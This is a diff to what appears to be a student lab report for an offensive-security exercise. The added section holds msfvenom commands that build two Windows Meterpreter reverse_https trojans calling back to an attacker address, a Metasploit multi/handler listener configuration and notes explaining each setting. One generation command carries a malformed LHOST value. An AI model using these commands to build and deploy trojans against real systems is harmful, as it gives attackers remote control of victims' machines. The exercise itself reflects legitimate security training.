@@ -10,11 +10,43 @@
 ## Phase 0: RAT Development
 #### Objective: Create and explain the options used to create a RAT and set up a listener.
 
-1. Create two RATs using msfvenom’s reverse_https meterpeter module and don’t use a port below 12000.
+1. Create **2** `RATs` using msfvenom’s `reverse_https` meterpeter module and **don’t use a port below 12000**.
 2. Set up one listener for the Phase 1 attack below.
 
 ### Documentation Requirement for Phase 0
 * **Report Section:** Document the exact commands used to generate the payloads and configure the listener. For each parameter set using set, provide a brief justification explaining why that specific value was selected (e.g., matching the LHOST from payload generation, selecting a high port for stealth).
+
+#### In Kali, Generate the `RATs` (Remote Access Trojan)
+```
+msfvenom -p windows/x64/meterpreter/reverse_https LHOST=10.0.17.25 LPORT=22222 -f exe -o rat1.exe
+```
+
+```
+msfvenom -p windows/x64/meterpreter/reverse_https LHOST=10.17.25 LPORT=33333 -f exe -o rat2.exe
+```
+
+
+#### Configure the Listener/Handler:
+```
+use exploit/multi/handler
+set payload windows/x64/meterpreter/reverse_https
+set LHOST 10.0.17.25
+set LPORT 22222
+exploit
+```
+
+#### Justification for the specific value in the configuration
+`use exploit/multi/handler`- This command generates the generic listener module, which waits for a **Meterpreter** callback from the target (Windows VM) and turns it into a session.
+
+`set payload windows/x64/meterpreter/reverse_https`- Tells the handler exactly what to expect, and it must match the payload built with **msfvenom**.
+
+`set LHOST 10.0.17.25`- This sets the address that the handler listens on to my **Kali/C2** machine, matching the LHOST baked into the payload.
+
+`set LPORT 22222`- This sets the port that the handler listens on, matching the payload’s LPORT so the callback connects.
+
+`exploit`- Makes the handler listen, launching the module and waiting for the session.
+
+
 
 
 ***
